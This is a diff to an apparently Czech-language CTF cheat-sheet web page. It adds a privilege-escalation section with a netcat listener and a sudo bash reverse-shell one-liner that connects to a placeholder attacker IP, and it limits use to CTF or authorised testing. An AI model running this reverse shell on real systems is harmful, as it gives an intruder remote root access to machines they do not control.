@@ -203,7 +203,21 @@ ls -la /etc/cron.*</code></pre>
         </details>
 
         <details>
-            <summary>6. Tipy a triky</summary>
+            <summary>6. Privilege Escalation - Reverse Shell</summary>
+            <div class="content">
+                <p>Použij pouze v CTF nebo na systému, kde máš povolení k testování. Tento postup funguje, pokud <code>sudo -l</code> dovoluje spustit <code>/bin/bash</code> jako root.</p>
+                <h3>1. Na svém stroji spusť posluchač</h3>
+                <pre><code>nc -lvnp 4444</code></pre>
+                <h3>2. Na cílovém stroji spusť shell přes sudo</h3>
+                <pre><code>sudo /bin/bash -c 'bash -i &gt;&amp; /dev/tcp/TVOJE_IP/4444 0&gt;&amp;1'</code></pre>
+                <p>Nahraď <code>TVOJE_IP</code> adresou, na kterou se cílový stroj může připojit. Pokud je vyžadováno heslo, <code>sudo</code> si o něj řekne.</p>
+                <h3>3. Ověř oprávnění</h3>
+                <pre><code>id</code></pre>
+            </div>
+        </details>
+
+        <details>
+            <summary>7. Tipy a triky</summary>
             <div class="content">
                 <h3>URL Encoding</h3>
                 <ul>
